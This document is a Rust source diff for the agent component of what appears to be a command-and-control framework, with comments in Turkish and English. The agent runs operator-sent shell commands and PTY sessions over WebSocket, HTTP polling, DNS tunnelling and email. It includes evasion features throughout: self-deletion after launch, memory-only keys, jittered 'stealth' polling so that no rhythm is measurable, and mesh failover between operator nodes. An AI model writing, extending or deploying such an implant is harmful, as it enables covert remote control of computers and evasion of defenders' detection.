@@ -4,9 +4,9 @@ use std::sync::{Arc, Mutex};
 use std::time::Duration;
 
 use crate::outbox::{Outbox, SendFn};
-use c2_noise::KeyStore;
 use crate::shell_batch::{BatchShell, BatchState};
 use crate::shell_pty::{DataCallback, PtyShell};
+use c2_noise::KeyStore;
 use c2_protocol::{b64_decode, b64_encode, msg};
 use futures_util::{SinkExt, StreamExt};
 use serde_json::{json, Value};
@@ -17,12 +17,12 @@ use tokio_tungstenite::tungstenite::Message;
 
 pub mod beacon;
 pub mod dns_client;
-pub mod rotation;
 pub mod download;
 pub mod logging;
 pub mod machine;
 pub mod mail_client;
 pub mod outbox;
+pub mod rotation;
 pub mod selfdestruct;
 pub mod session;
 pub mod shell_batch;
@@ -30,27 +30,27 @@ pub mod shell_pty;
 
 #[derive(clap::Args)]
 pub struct AgentArgs {
-    
-    
+    /// Provisioning gateway, ör. 127.0.0.1:8081. Verilirse transport ve tüm
+    /// endpoint bilgileri sunucudan alınır; diğer endpoint argümanları gerekmez.
     #[arg(long, env = "C2_GATEWAY")]
     gateway: Option<String>,
-    
+    /// İlk kayıt için enrollment token (diske yazılmaz, sadece bu süreçte).
     #[arg(long, env = "C2_ENROLL")]
     enroll: Option<String>,
-    
+    /// Sunucunun verdiği id + session token'ın tutulduğu dosya.
     #[arg(long, default_value = "c2-agent.state")]
     state: std::path::PathBuf,
-    
-    
+    /// Sunucunun Noise statik public key'i (hex). Build sirasinda
+    /// C2_SERVER_PUBKEY ile de gomulebilir.
     #[arg(long, env = "C2_SERVER_PUBKEY")]
     server_pubkey: Option<String>,
-    
+    /// Agent'in kalici statik anahtar dosyasi.
     #[arg(long, default_value = "c2-agent.key")]
     key: std::path::PathBuf,
-    
+    /// Handshake prologue'una giren kampanya kimligi.
     #[arg(long, default_value = "default")]
     campaign: String,
-    
+    /// ws://host:port — ws/http modunda gerekli, dns modunda gerekmez
     #[arg(long)]
     server: Option<String>,
     #[arg(long, env = "C2_TOKEN")]
@@ -59,32 +59,32 @@ pub struct AgentArgs {
     id: Option<String>,
     #[arg(long, value_delimiter = ',')]
     tags: Vec<String>,
-    
+    /// ws | http-poll | dns (boşsa --dns-server'a göre seçilir)
     #[arg(long, default_value = "")]
     transport: String,
-    
+    /// DNS tunnel sunucusu, ör. 127.0.0.1:5353; verilirse transport dns olur
     #[arg(long)]
     dns_server: Option<String>,
-    
+    /// Mail gönderimi (SMTP), ör. 127.0.0.1:25
     #[arg(long)]
     mail_smtp: Option<String>,
-    
+    /// Mail okuma: imap://host:port veya pop://host:port
     #[arg(long)]
     mail_read: Option<String>,
     #[arg(long)]
     mail_user: Option<String>,
     #[arg(long)]
     mail_pass: Option<String>,
-    
+    /// Agent'ın kendi posta adresi (sunucu buraya yanıt/komut yollar)
     #[arg(long)]
     mail_address: Option<String>,
-    
+    /// Sunucunun posta adresi (agent buraya gönderir)
     #[arg(long)]
     mail_server_address: Option<String>,
-    
+    /// Bu dosyayı başlattıktan sonra diskten sil (fileless bootstrap).
     #[arg(long)]
     self_delete: bool,
-    
+    /// Kendi terminalinde ayrintili log goster (diske asla yazmaz).
     #[arg(long)]
     debug: bool,
 }
@@ -111,39 +111,39 @@ pub(crate) struct Runtime {
     connected: Arc<AtomicBool>,
     ws_pending: Arc<AtomicBool>,
     poll_cancel: Arc<AtomicBool>,
-    
+    /// Bumped on every transport swap so stale retries go quiet.
     epoch: Arc<AtomicU64>,
     batch: tokio::sync::Mutex<BatchShell>,
     pty: tokio::sync::Mutex<Option<PtyShell>>,
     outbox: Outbox,
-    
+    /// Largest download chunk this transport can carry in one frame.
     download_cap: Arc<AtomicUsize>,
-    
+    /// Broker message ids already handled (delivery is at least once).
     seen_messages: Mutex<HashSet<String>>,
-    
+    /// Files this install owns; deleted when the server uninstalls it.
     state_path: std::path::PathBuf,
     key_path: std::path::PathBuf,
-    
+    /// Offline beacon targets: one per mesh node, picked at random.
     beacons: Mutex<Vec<beacon::Settings>>,
-    
-    
+    /// Mesh nodes this agent can talk to at the same time (HTTP result path)
+    /// and the node that currently owns the active channel.
     node_plans: Mutex<Vec<NodePlan>>,
     current_node: Mutex<String>,
-    
+    /// Mesh credential, so any node can re-admit this agent.
     mesh_credential: Mutex<Option<Value>>,
 }
 
-
+/// One mesh node the agent may send frames to in parallel.
 #[derive(Debug, Clone)]
 pub(crate) struct NodePlan {
     pub node: String,
-    
+    /// Where to re-provision this node (gateway address + pinned key).
     pub gateway: String,
     pub pin: [u8; c2_noise::KEY_LEN],
     pub http_url: String,
     pub token: String,
     pub session: Option<String>,
-    
+    /// Last config this node handed out, for a channel switch.
     pub config: Value,
 }
 
@@ -181,8 +181,8 @@ fn spawn_ws(rt: Arc<Runtime>, ws_url: String, epoch: u64) -> JoinHandle<()> {
         rt.connected.store(true, Ordering::SeqCst);
         rt.ws_pending.store(false, Ordering::SeqCst);
 
-        
-        
+        // Writes go through their own task so a slow socket can never stall
+        // reading pings, tasks and PTY input.
         let (write_tx, mut write_rx) = mpsc::unbounded_channel::<Message>();
         let writer = tokio::spawn(async move {
             while let Some(message) = write_rx.recv().await {
@@ -319,15 +319,43 @@ pub(crate) fn route_incoming(rt: &Runtime, value: &Value) {
             }
         }
         Some(msg::UNINSTALL) => {
-            
-            
-            
+            // The operator removed this agent: drop the local identity and
+            // leave. The enrollment credential was never on disk, so this
+            // install cannot come back on its own.
             let _ = std::fs::remove_file(&rt.state_path);
             let _ = std::fs::remove_file(&rt.key_path);
             tracing::debug!("agent uninstalled by the server");
             std::process::exit(0);
         }
         _ => {}
+    }
+}
+
+/// Sleeps for `next`, clamped to a sane range. Stealth agents stretch it by up
+/// to 4x so no poll rhythm is measurable; `None` (an older server) means the
+/// caller is free to poll again immediately.
+fn poll_delay(next_ms: Option<u64>, stealth: bool, min_ms: u64, max_ms: u64) -> Duration {
+    let Some(next) = next_ms else {
+        return Duration::ZERO;
+    };
+    let next = next.clamp(min_ms, max_ms);
+    if !stealth {
+        return Duration::from_millis(next);
+    }
+    let extra = rand::random::<u64>() % (next * 3).max(1);
+    Duration::from_millis(next + extra)
+}
+
+/// Cancel-aware sleep: a transport swap must take effect quickly, not after a
+/// multi-second poll delay.
+async fn poll_sleep(cancel: Arc<AtomicBool>, delay: Duration) {
+    let deadline = tokio::time::Instant::now() + delay;
+    while !cancel.load(Ordering::SeqCst) {
+        let left = deadline.saturating_duration_since(tokio::time::Instant::now());
+        if left.is_zero() {
+            break;
+        }
+        tokio::time::sleep(left.min(Duration::from_millis(250))).await;
     }
 }
 
@@ -362,80 +390,94 @@ fn start_poll(rt: Arc<Runtime>, http_url: String) -> JoinHandle<()> {
             })
         };
 
-        let heartbeat = {
-            let client = client.clone();
-            let base = http_url.clone();
-            let token = rt.token.clone();
-            let hello = hello_value(&rt);
-            let agent_id = rt.agent_id.clone();
-            let cancel = rt.poll_cancel.clone();
-            tokio::spawn(async move {
-                let mut tick = tokio::time::interval(Duration::from_secs(15));
-                loop {
-                    tick.tick().await;
-                    if cancel.load(Ordering::SeqCst) {
-                        break;
-                    }
-                    let body = json!({
-                        "agent": agent_id,
-                        "host": hello.get("host").cloned().unwrap_or(Value::Null),
-                        "user": hello.get("user").cloned().unwrap_or(Value::Null),
-                        "os": hello.get("os").cloned().unwrap_or(Value::Null),
-                        "tags": hello.get("tags").cloned().unwrap_or(Value::Null),
-                    });
-                    let _ = client
-                        .post(format!("{base}/heartbeat"))
-                        .header("X-C2-Agent", &agent_id)
-                        .bearer_auth(&token)
-                        .json(&body)
-                        .send()
-                        .await;
-                }
-            })
-        };
-
+        // The first poll carries the hello, which is the only registration a
+        // poll agent needs; there is no periodic heartbeat any more.
+        let hello = hello_value(&rt);
+        let mut first = true;
+        let mut backoff = Duration::from_secs(1);
         while !rt.poll_cancel.load(Ordering::SeqCst) {
-            let response = client
-                .get(format!("{}/poll?agent={}", http_url, rt.agent_id))
-                .header("X-C2-Agent", rt.agent_id.as_str())
-                .bearer_auth(&rt.token)
-                .send()
-                .await;
-            if let Ok(response) = response {
-                if let Ok(value) = response.json::<Value>().await {
-                    if let Some(tasks) = value.get("tasks").and_then(Value::as_array) {
-                        for task in tasks {
-                            if let (Some(id), Some(cmd)) = (
-                                task.get("id").and_then(Value::as_u64),
-                                task.get("cmd").and_then(Value::as_str),
-                            ) {
-                                route_incoming(
-                                    &rt,
-                                    &json!({ "type": msg::TASK, "id": id, "cmd": cmd }),
-                                );
-                            }
-                        }
-                    }
-                    if let Some(chunks) = value.get("ptyIn").and_then(Value::as_array) {
-                        for chunk in chunks {
-                            if let Some(data) = chunk.as_str() {
-                                route_incoming(&rt, &json!({ "type": msg::PTY_IN, "data": data }));
-                            }
-                        }
-                    }
-                    if let Some(items) = value.get("control").and_then(Value::as_array) {
-                        for item in items {
-                            
-                            
-                            route_incoming(&rt, item);
-                        }
-                    }
-                }
+            let url = format!("{}/poll?agent={}", http_url, rt.agent_id);
+            let request = if first {
+                client.post(url).json(&hello)
+            } else {
+                client.get(url)
             }
+            .header("X-C2-Agent", rt.agent_id.as_str())
+            .bearer_auth(&rt.token);
+            let response = request.send().await;
+            first = false;
+            let (next_ms, replied) = match response {
+                Ok(response) => match response.json::<Value>().await {
+                    Ok(value) => {
+                        backoff = Duration::from_secs(1);
+                        if let Some(tasks) = value.get("tasks").and_then(Value::as_array) {
+                            for task in tasks {
+                                if let (Some(id), Some(cmd)) = (
+                                    task.get("id").and_then(Value::as_u64),
+                                    task.get("cmd").and_then(Value::as_str),
+                                ) {
+                                    route_incoming(
+                                        &rt,
+                                        &json!({ "type": msg::TASK, "id": id, "cmd": cmd }),
+                                    );
+                                }
+                            }
+                        }
+                        if let Some(chunks) = value.get("ptyIn").and_then(Value::as_array) {
+                            for chunk in chunks {
+                                if let Some(data) = chunk.as_str() {
+                                    route_incoming(
+                                        &rt,
+                                        &json!({ "type": msg::PTY_IN, "data": data }),
+                                    );
+                                }
+                            }
+                        }
+                        if let Some(items) = value.get("control").and_then(Value::as_array) {
+                            for item in items {
+                                // Reconfigure and download frames arrive here
+                                // over the pull transport; route them like any
+                                // other.
+                                route_incoming(&rt, item);
+                            }
+                        }
+                        if let Some(items) = value.get("messages").and_then(Value::as_array) {
+                            for item in items {
+                                // Broker deliveries ride the same reply;
+                                // without this the default poll transport would
+                                // never receive a published message.
+                                route_incoming(&rt, item);
+                            }
+                        }
+                        (value.get("nextMs").and_then(Value::as_u64), true)
+                    }
+                    Err(_) => (None, false),
+                },
+                Err(_) => (None, false),
+            };
+            let stealth = rt
+                .beacons
+                .lock()
+                .map(|beacons| beacons.iter().any(|settings| settings.stealth()))
+                .unwrap_or(false);
+            let delay = match next_ms {
+                Some(next) => poll_delay(Some(next), stealth, 200, 3_600_000),
+                // A reply without `nextMs` comes from an older server, which
+                // already paced us by holding the request open: poll again.
+                None if replied => Duration::ZERO,
+                None => {
+                    // Failed request: back off exponentially, with jitter,
+                    // instead of hot-looping.
+                    let jitter = Duration::from_millis(rand::random::<u64>() % 500);
+                    let delay = backoff + jitter;
+                    backoff = (backoff * 2).min(Duration::from_secs(60));
+                    delay
+                }
+            };
+            poll_sleep(rt.poll_cancel.clone(), delay).await;
         }
 
         poster.abort();
-        heartbeat.abort();
         rt.connected.store(false, Ordering::SeqCst);
     })
 }
@@ -484,8 +526,8 @@ async fn handle_task(rt: Arc<Runtime>, id: u64, cmd: String) {
     rt.outbox.enqueue(payload.to_string());
 }
 
-
-
+/// A broker message: run its command (if any), then acknowledge with the
+/// result so the server can advance this agent's cursor.
 async fn handle_message(rt: Arc<Runtime>, message: Value) {
     let Some(id) = message
         .get("id")
@@ -503,12 +545,12 @@ async fn handle_message(rt: Arc<Runtime>, message: Value) {
     };
     let seq = message.get("seq").and_then(Value::as_i64).unwrap_or(0);
 
-    
+    // At-least-once delivery: never run the same message twice.
     {
         let mut seen = rt.seen_messages.lock().expect("seen messages");
         if seen.contains(&id) {
-            
-            
+            // Already executed and acked: stay quiet so the server keeps the
+            // first (real) result instead of a "duplicate" placeholder.
             return;
         }
         if seen.len() > 4096 {
@@ -629,7 +671,7 @@ struct Resolved {
     http_url: String,
     force_poll: bool,
     dns_server: Option<String>,
-    
+    /// Opaque routing label and per-agent frame key from provisioning.
     dns_label: Option<String>,
     dns_key: Option<[u8; 32]>,
     dns_suffix: String,
@@ -646,8 +688,12 @@ fn resolved_from_args(args: &AgentArgs) -> Result<Resolved, String> {
     let transport = if args.transport.is_empty() {
         if args.dns_server.is_some() {
             "dns".to_string()
+        } else if std::env::var("C2_FORCE_POLL").ok().as_deref() == Some("1") {
+            // Test/compat override for the starting transport only; a later
+            // server reconfigure (attach, migration) always wins.
+            "poll".to_string()
         } else {
-            inferred_mail.unwrap_or("ws").to_string()
+            inferred_mail.unwrap_or("poll").to_string()
         }
     } else {
         args.transport.clone()
@@ -655,7 +701,7 @@ fn resolved_from_args(args: &AgentArgs) -> Result<Resolved, String> {
     let is_dns = transport.eq_ignore_ascii_case("dns");
     let is_mail = transport.to_ascii_lowercase().starts_with("mail");
     if is_dns && args.dns_server.is_none() {
-        return Err("--dns-server is required for --transport dns".to_string());
+        return Err("--transport dns icin --dns-server gerekli".to_string());
     }
     if is_mail {
         let absent: Vec<&str> = [
@@ -670,12 +716,12 @@ fn resolved_from_args(args: &AgentArgs) -> Result<Resolved, String> {
         .filter_map(|(missing, flag)| missing.then_some(flag))
         .collect();
         if !absent.is_empty() {
-            return Err(format!("missing mail parameter: {}", absent.join(", ")));
+            return Err(format!("mail icin eksik parametre: {}", absent.join(", ")));
         }
     }
     if !is_dns && !is_mail && args.server.is_none() {
         return Err(
-            "--server is required for ws/http (or use --dns-server / mail parameters, or --gateway)"
+            "ws/http icin --server gerekli (veya --dns-server / mail parametreleri, ya da --gateway)"
                 .to_string(),
         );
     }
@@ -710,8 +756,8 @@ fn resolved_from_args(args: &AgentArgs) -> Result<Resolved, String> {
         http_url,
         force_poll: false,
         dns_server: args.dns_server.clone(),
-        
-        
+        // Direct mode has no provisioning: the label is the agent id and
+        // frames are not sealed. Provisioned agents always use the key.
         dns_label: None,
         dns_key: None,
         dns_suffix: c2_dns::DEFAULT_SUFFIX.to_string(),
@@ -735,7 +781,7 @@ fn resolved_from_config(config: &Value, hello: &mut Value) -> Result<Resolved, S
     let transport = config
         .get("transport")
         .and_then(Value::as_str)
-        .unwrap_or("ws")
+        .unwrap_or("poll")
         .to_string();
     let ws_url = config
         .get("wsUrl")
@@ -761,13 +807,21 @@ fn resolved_from_config(config: &Value, hello: &mut Value) -> Result<Resolved, S
     let is_dns = transport.eq_ignore_ascii_case("dns");
     let is_mail = transport.to_ascii_lowercase().starts_with("mail");
     if is_dns && dns_server.is_none() {
-        return Err("provision: missing dns endpoint".to_string());
+        return Err("provision: dns endpoint eksik".to_string());
     }
     if is_mail && mail.is_none() {
-        return Err("provision: missing mail settings".to_string());
+        return Err("provision: mail ayarlari eksik".to_string());
     }
-    if !is_dns && !is_mail && ws_url.is_empty() {
-        return Err("provision: missing ws endpoint".to_string());
+    if !is_dns && !is_mail {
+        // Poll rides plain HTTP; only WS needs a websocket endpoint.
+        let endpoint = if transport.eq_ignore_ascii_case("poll") {
+            &http_url
+        } else {
+            &ws_url
+        };
+        if endpoint.is_empty() {
+            return Err(format!("provision: {transport} endpoint eksik"));
+        }
     }
     let dns_label = config
         .get("dnsLabel")
@@ -846,8 +900,8 @@ async fn try_provision(
         let mut stream = tokio::net::TcpStream::connect(gateway)
             .await
             .map_err(|error| format!("gateway connect {gateway}: {error}"))?;
-        
-        
+        // Noise XK: the server must prove the pinned static key, and we must
+        // prove ours. Nothing above this layer is in the clear.
         let prologue = c2_noise::prologue(campaign);
         let mut initiator =
             c2_noise::Initiator::new(pinned, keys, &prologue).map_err(|error| error.to_string())?;
@@ -859,8 +913,8 @@ async fn try_provision(
             .await
             .map_err(|error| error.to_string())?
             .ok_or_else(|| "gateway closed during handshake".to_string())?;
-        
-        
+        // Message 2 carries the server's freshness challenge; echoing it
+        // makes a captured request useless in any other handshake.
         let challenge = initiator
             .read(&second)
             .map_err(|error| format!("handshake: {error}"))?;
@@ -914,7 +968,7 @@ async fn try_provision(
     Ok(value)
 }
 
-
+/// Extracts one beacon target from a provisioning config.
 fn beacon_settings(config: &Value) -> Option<beacon::Settings> {
     let block = config.get("beacon")?;
     let server = block.get("server")?.as_str()?.to_string();
@@ -953,7 +1007,7 @@ fn pinned_server_key(args: &AgentArgs) -> Result<[u8; c2_noise::KEY_LEN], String
         .or_else(|| option_env!("C2_SERVER_PUBKEY").map(str::to_string));
     let Some(text) = text else {
         return Err(
-            "server public key required: --server-pubkey <hex>, C2_SERVER_PUBKEY, or C2_SERVER_PUBKEY at build time"
+            "sunucu public key gerekli: --server-pubkey <hex>, C2_SERVER_PUBKEY ya da build sirasinda C2_SERVER_PUBKEY"
                 .to_string(),
         );
     };
@@ -1019,8 +1073,8 @@ pub async fn run(args: AgentArgs) {
         hello["mailbox"] = json!(mailbox);
     }
 
-    
-    
+    // The agent's static Noise keypair. Only needed when talking to a
+    // gateway; without one the transport is configured by hand.
     let noise_identity = if args.gateway.is_some() {
         let pinned = match pinned_server_key(&args) {
             Ok(pinned) => pinned,
@@ -1030,8 +1084,8 @@ pub async fn run(args: AgentArgs) {
             }
         };
         let keys = if fileless {
-            
-            
+            // Nothing may touch the disk: the identity lives for this run.
+            // Drop the lock before generating, or the store below deadlocks.
             let cached = { memory_keys.lock().expect("keys").as_ref().cloned() };
             match cached {
                 Some(keys) => keys,
@@ -1072,8 +1126,7 @@ pub async fn run(args: AgentArgs) {
     let mut resolved = match args.gateway.clone() {
         Some(gateway) => {
             let identity = noise_identity.as_ref().expect("checked above");
-            let reply =
-                provision_loop(&gateway, &hello, args.enroll.as_deref(), identity).await;
+            let reply = provision_loop(&gateway, &hello, args.enroll.as_deref(), identity).await;
             if let Some(id) = reply
                 .get("agent")
                 .or_else(|| reply.get("id"))
@@ -1087,8 +1140,8 @@ pub async fn run(args: AgentArgs) {
                 hello["session"] = json!(token);
             }
             if let Some(token) = reply.get("token").and_then(Value::as_str) {
-                
-                
+                // Per-agent data-channel bearer; the only fleet-wide secret
+                // is the server public key.
                 hello["token"] = json!(token);
                 tracing::debug!(agent = %agent_id, "agent token issued");
             }
@@ -1101,13 +1154,19 @@ pub async fn run(args: AgentArgs) {
                             .get("session")
                             .and_then(Value::as_str)
                             .map(str::to_string),
-                        token: hello.get("token").and_then(Value::as_str).map(str::to_string),
+                        token: hello
+                            .get("token")
+                            .and_then(Value::as_str)
+                            .map(str::to_string),
                     },
                 );
             }
-            let config = reply.get("config").cloned().unwrap_or_else(|| reply.clone());
-            
-            
+            let config = reply
+                .get("config")
+                .cloned()
+                .unwrap_or_else(|| reply.clone());
+            // Other mesh nodes: adopt each one with the shared credential so
+            // any node can serve this agent, and collect their beacon targets.
             if let Some(settings) = beacon_settings(&config) {
                 beacons.push(settings);
             }
@@ -1130,7 +1189,10 @@ pub async fn run(args: AgentArgs) {
                     pin: primary_pin,
                     http_url: url.to_string(),
                     token: token.to_string(),
-                    session: hello.get("session").and_then(Value::as_str).map(str::to_string),
+                    session: hello
+                        .get("session")
+                        .and_then(Value::as_str)
+                        .map(str::to_string),
                     config: config.clone(),
                 });
             }
@@ -1149,8 +1211,8 @@ pub async fn run(args: AgentArgs) {
                 let Some(gateway) = node.get("gateway").and_then(Value::as_str) else {
                     continue;
                 };
-                
-                
+                // The node that just answered was provisioned above; adopting
+                // it again would only churn its bearer.
                 if node.get("node").and_then(Value::as_str) == Some(current_node.as_str()) {
                     continue;
                 }
@@ -1285,8 +1347,8 @@ pub async fn run(args: AgentArgs) {
     let mut epoch = 0u64;
     let mut handles: Vec<JoinHandle<()>> = Vec::new();
     start_transport(&rt, &resolved, epoch, &mut handles);
-    
-    
+    // Beacon and rotation are not transports: a channel swap must not abort
+    // them (the reconfigure path drains `handles`).
     if !beacons.is_empty() {
         tokio::spawn(beacon::run(rt.clone()));
     }
@@ -1299,9 +1361,9 @@ pub async fn run(args: AgentArgs) {
         }
     }
 
-    
-    
-    
+    // Keep the short-lived session alive while this process runs. If the
+    // session was revoked or expired, fall back to the enrollment token when
+    // one was supplied at startup.
     if args.gateway.is_some() {
         let rt = rt.clone();
         let enroll = args.enroll.clone();
@@ -1314,8 +1376,8 @@ pub async fn run(args: AgentArgs) {
                 if hello.get("session").is_none() {
                     continue;
                 }
-                
-                
+                // Refresh whichever node currently carries the channel; in
+                // stealth mode that is not always the first one.
                 let current = rt
                     .current_node
                     .lock()
@@ -1353,11 +1415,14 @@ pub async fn run(args: AgentArgs) {
                         }
                         set_hello(&rt, updated);
                         if let Ok(mut plans) = rt.node_plans.lock() {
-                            if let Some(entry) = plans.iter_mut().find(|entry| entry.node == plan.node) {
+                            if let Some(entry) =
+                                plans.iter_mut().find(|entry| entry.node == plan.node)
+                            {
                                 if let Some(token) = reply.get("token").and_then(Value::as_str) {
                                     entry.token = token.to_string();
                                 }
-                                if let Some(session) = reply.get("session").and_then(Value::as_str) {
+                                if let Some(session) = reply.get("session").and_then(Value::as_str)
+                                {
                                     entry.session = Some(session.to_string());
                                 }
                             }
@@ -1479,9 +1544,9 @@ pub async fn run(args: AgentArgs) {
                                 rt.download_cap
                                     .store(download_cap(&next.transport), Ordering::SeqCst);
                                 if !transport_supports_pty(&next.transport) {
-                                    
-                                    
-                                    
+                                    // dns/mail cannot carry PTY frames: drop the
+                                    // shell instead of leaving it talking to a
+                                    // channel that discards its output.
                                     if let Some(mut shell) = rt.pty.lock().await.take() {
                                         shell.kill();
                                         tracing::info!(
@@ -1511,8 +1576,8 @@ fn transport_supports_pty(transport: &str) -> bool {
 
 fn download_cap(transport: &str) -> usize {
     if transport.eq_ignore_ascii_case("dns") {
-        
-        
+        // Query names carry 35 bytes per packet and the server reassembles at
+        // most MAX_FRAME_CHUNKS of them.
         1000
     } else if transport.to_ascii_lowercase().starts_with("mail") {
         16 * 1024
@@ -1529,8 +1594,8 @@ fn start_transport(
 ) {
     if resolved.transport.eq_ignore_ascii_case("dns") {
         let server = resolved.dns_server.clone().expect("resolved");
-        
-        
+        // The DNS loop only moves frames; task execution stays on the event
+        // loop, exactly like the WS and poll transports.
         handles.push(tokio::spawn(dns_client::run(
             rt.clone(),
             server,
@@ -1548,9 +1613,56 @@ fn start_transport(
             address,
             server_address,
         )));
-    } else if resolved.force_poll || std::env::var("C2_FORCE_POLL").ok().as_deref() == Some("1") {
+    } else if resolved.force_poll {
         handles.push(start_poll(rt.clone(), resolved.http_url.clone()));
     } else {
         handles.push(spawn_ws(rt.clone(), resolved.ws_url.clone(), epoch));
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn poll_needs_only_an_http_endpoint() {
+        let mut hello = json!({});
+        let config = json!({
+            "transport": "poll",
+            "httpUrl": "http://127.0.0.1:8080",
+        });
+        let resolved = resolved_from_config(&config, &mut hello).expect("poll config");
+        assert_eq!(resolved.transport, "poll");
+        assert!(resolved.force_poll);
+    }
+}
+
+#[cfg(test)]
+mod poll_tests {
+    use super::*;
+
+    #[test]
+    fn poll_delay_clamps_and_defaults() {
+        assert_eq!(poll_delay(None, false, 200, 3_600_000), Duration::ZERO);
+        assert_eq!(
+            poll_delay(Some(0), false, 200, 3_600_000),
+            Duration::from_millis(200)
+        );
+        assert_eq!(
+            poll_delay(Some(u64::MAX), false, 200, 3_600_000),
+            Duration::from_millis(3_600_000)
+        );
+        assert_eq!(
+            poll_delay(Some(5_000), false, 200, 3_600_000),
+            Duration::from_millis(5_000)
+        );
+    }
+
+    #[test]
+    fn stealth_delay_expands_between_one_and_four_times() {
+        for _ in 0..200 {
+            let delay = poll_delay(Some(5_000), true, 200, 3_600_000).as_millis() as u64;
+            assert!((5_000..20_000).contains(&delay), "delay={delay}");
+        }
     }
 }
